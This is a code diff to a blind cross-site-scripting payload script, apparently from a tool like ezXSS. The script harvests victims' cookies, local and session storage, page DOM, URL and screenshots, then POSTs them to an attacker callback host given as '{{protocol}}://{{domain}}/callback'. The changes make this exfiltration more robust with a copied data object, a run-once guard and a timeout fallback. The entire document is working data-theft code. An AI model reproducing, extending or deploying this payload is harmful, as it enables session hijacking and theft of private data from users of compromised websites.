@@ -12,6 +12,8 @@ function ez_has(list, value) {
 
 function ez_cb(e, t, o) {
     o = void 0 !== o ? o : 0;
+    var d = {}, dk;
+    for (dk in e) if (e.hasOwnProperty(dk)) d[dk] = e[dk];
     var s, n = "{{protocol}}://{{domain}}/callback";
     (s = window.XMLHttpRequest ? new XMLHttpRequest : new ActiveXObject("Microsoft.XMLHTTP")).open("POST", n, !0);
     s.setRequestHeader("Content-type", "text/plain");
@@ -21,24 +23,23 @@ function ez_cb(e, t, o) {
                 null !== t && t(s.responseText);
             } else {
                 if (0 === s.status) {
-                    "function" == typeof ez_bc && ez_bc(e);
+                    "function" == typeof ez_bc && ez_bc(d);
                 }
-                var n = e;
                 if (0 === o) {
-                    n.cookies = "";
-                    n.localstorage = "";
-                    n.sessionstorage = "";
-                    n.dom = "Error callback: " + s.status;
-                    n.screenshot = "";
-                    ez_cb(n, t, 1);
+                    d.cookies = "";
+                    d.localstorage = "";
+                    d.sessionstorage = "";
+                    d.dom = "Error callback: " + s.status;
+                    d.screenshot = "";
+                    ez_cb(d, t, 1);
                 }
             }
         }
     };
     try {
-        s.send(ez_se(e));
+        s.send(ez_se(d));
     } catch (n) {
-        "function" == typeof ez_bc && ez_bc(e);
+        "function" == typeof ez_bc && ez_bc(d);
     }
 }
 
@@ -132,7 +133,9 @@ function ez_cg(cb) {
 }
 
 function ez_hL() {
-    var cspDone = !1, cspNext = null;
+    if (ez_started) return;
+    ez_started = !0;
+    var cspDone = !1, cspNext = null, ez_once = !1;
     if (!ez_has(ez_nc, 'csp')) { ez_cg(function () { cspDone = !0; cspNext && cspNext(); }); } else { cspDone = !0; }
     try { ez_rD.uri = ez_n(location.toString()); } catch (t) { ez_rD.uri = ""; }
     try { ez_rD.cookies = ez_n(document.cookie); } catch (e) { ez_rD.cookies = ""; }
@@ -171,8 +174,16 @@ function ez_hL() {
         y();
     }
 
+    setTimeout(function () {
+        if (ez_once) return;
+        if (void 0 === ez_rD.screenshot) ez_rD.screenshot = "";
+        y();
+    }, 5e3);
+
     function y() {
         var go = function () {
+            if (ez_once) return;
+            ez_once = !0;
             ez_s();
             ez_nW();
             ez_fin();
@@ -187,8 +198,12 @@ function ez_p() {
     "function" == typeof ez_persist && ez_persist();
 }
 
+function ez_ncb(o) {
+    for (var t = 0, n = ez_nc.length; t < n; ++t) o[ez_nc[t]] = "Not collected";
+}
+
 function ez_s() {
-    for (var t = 0, n = ez_nc.length; t < n; ++t) ez_rD[ez_nc[t]] = "Not collected";
+    ez_ncb(ez_rD);
 }
 
 function ez_cp() {
@@ -244,6 +259,7 @@ function ez_as() {
                                         localstorage: ez_n(c.localStorage || window.localStorage),
                                         payload: "/*ez:payload*/"
                                     };
+                                ez_ncb(h);
                                 ez_cb(h, null);
                                 for (var l = a.getElementsByTagName("a"), u = 0; u < l.length; u++) try {
                                     var d = l[u].getAttribute("href"), f = s(l[u], d);
@@ -293,7 +309,7 @@ function ez_dc(e) {
                 sessionstorage: ez_n(window.sessionStorage),
                 localstorage: ez_n(window.localStorage),
                 payload: "/*ez:payload*/"
-            }, ez_cb(cbdata, null));
+            }, ez_ncb(cbdata), ez_cb(cbdata, null));
         };
         a.open("GET", o, !0);
         a.send(null);
@@ -341,6 +357,8 @@ function ez_aE(t, e, n) {
 }
 
 var ez_rD = {};
+
+var ez_started = !1;
 
 var ez_bid = (function () {
     var s = "", c = "abcdefghijklmnopqrstuvwxyz0123456789", i;
@@ -401,7 +419,7 @@ function ez_a(k, v) {
 /*ez:extensions*/
 
 if ("complete" === document.readyState) ez_hL();
-else {
+else (function () {
     var t = setTimeout(function () { ez_hL(); }, 2e3);
     ez_aE(window, "load", function () { clearTimeout(t); ez_hL(); });
-}
+})();
